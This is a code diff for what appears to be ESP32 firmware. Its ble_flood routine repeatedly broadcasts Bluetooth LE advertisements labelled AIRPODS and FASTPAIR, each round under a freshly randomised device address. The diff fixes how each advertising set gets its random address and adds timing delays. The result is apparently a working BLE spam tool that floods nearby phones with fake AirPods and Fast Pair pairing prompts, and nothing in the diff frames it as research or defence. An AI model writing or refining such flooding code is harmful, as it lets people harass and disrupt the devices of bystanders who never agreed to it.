@@ -71,10 +71,12 @@ void ble_down(void) {
   s_bt_up = false;
 }
 
-static void adv_once(const uint8_t *data, size_t len) {
+static void adv_once(const uint8_t *data, size_t len, const esp_bd_addr_t rand_a) {
   uint8_t inst = 0;
   esp_ble_gap_ext_adv_set_params(inst, &EXT_ADV);
+  esp_ble_gap_ext_adv_set_rand_addr(inst, (uint8_t *)rand_a);
   esp_ble_gap_config_ext_adv_data_raw(inst, (uint32_t)len, data);
+  vTaskDelay(pdMS_TO_TICKS(10));
   esp_ble_gap_ext_adv_t ext_adv = {
       .instance = inst,
       .duration = 0,
@@ -83,6 +85,7 @@ static void adv_once(const uint8_t *data, size_t len) {
   esp_ble_gap_ext_adv_start(1, &ext_adv);
   vTaskDelay(pdMS_TO_TICKS(60));
   esp_ble_gap_ext_adv_stop(1, &inst);
+  vTaskDelay(pdMS_TO_TICKS(15));
 }
 
 void ble_flood(uint16_t rounds) {
@@ -96,10 +99,9 @@ void ble_flood(uint16_t rounds) {
     for (int i = 0; i < 6; i++)
       a[i] = esp_random() & 0xFF;
     a[0] |= 0xC0; /* static random address */
-    esp_ble_gap_set_rand_addr(a);
 
-    adv_once(AIRPODS, sizeof AIRPODS);
-    adv_once(FASTPAIR, sizeof FASTPAIR);
+    adv_once(AIRPODS, sizeof AIRPODS, a);
+    adv_once(FASTPAIR, sizeof FASTPAIR, a);
 
     if (r % 4 == 0)
       sc_out("X,%lu,ble,%u,run\n", (unsigned long)(esp_timer_get_time() / 1000),
